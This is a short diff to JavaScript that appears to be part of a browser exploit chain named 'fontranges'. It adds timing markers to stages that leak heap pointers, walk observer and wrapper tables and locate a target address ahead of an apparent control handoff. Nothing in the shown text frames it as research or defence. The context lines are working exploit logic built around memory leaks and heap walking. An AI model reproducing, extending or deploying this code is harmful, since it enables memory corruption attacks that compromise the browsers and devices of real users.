@@ -337,6 +337,7 @@ async function fr_walk_step(idx) {
     if (vt_ok && otl !== 0 && fr_is_heap(otl, oth)) {
       fr_obs_client = fr_current_client;
       fr_obs_table = { lo: otl, hi: oth };
+      mark_time('fontranges: observer table found');
       fr_walk_mode = 'OBSERVER-IMPL';
       await fr_async_redirect(fr_ptr(otl, oth), 'OBSERVER-TABLE');
       return true;
@@ -406,6 +407,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_observer = { lo: ol, hi: oh };
+    mark_time('fontranges: observer found');
     fr_walk_mode = 'WRAPPER';
     await fr_async_redirect(fr_ptr(ol, oh), 'OBSERVER');
     return true;
@@ -423,6 +425,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_wrapper = { lo: wl, hi: wh };
+    mark_time('fontranges: wrapper found');
     fr_walk_mode = 'FUNCTION';
     await fr_async_redirect(fr_ptr(wl, wh), 'ORIG-WRAPPER');
     return true;
@@ -460,6 +463,7 @@ async function fr_walk_step(idx) {
     }
     fr_M = fr_B + FR_ZERO_SCAN_OFF + run * 8;
     fr_log('ZERO-RUN', 'off=0x' + (run * 8).toString(16) + ';M=0x' + hex64(fr_M));
+    mark_time('fontranges: zero run found');
     fr_walk_mode = 'DONE';
     return true;
   }
@@ -511,6 +515,7 @@ async function fr_init_walk() {
       if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
     }
     fr_log('BUCKET-COUNT', fr_bucket_list.length);
+    mark_time('fontranges: buckets collected');
     if (!fr_bucket_list.length) {
       fr_abort('no-client-bucket');
       return;
@@ -561,6 +566,7 @@ function fr_finish_init() {
       fr_abort('HANDOFF_WRAPPER_MISS');
       return;
     }
+    mark_time('fontranges: wrapper impl validated');
     target = fr_face5;
     if (!target) {
       fr_abort('HANDOFF_TARGET_MISS');
@@ -675,6 +681,7 @@ function fr_init_stage_one() {
       return;
     }
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
+    mark_time('fontranges: stage1 leak found');
     fr_init_stage_two();
   }, FR_STAGE_DELAY_MS);
 }
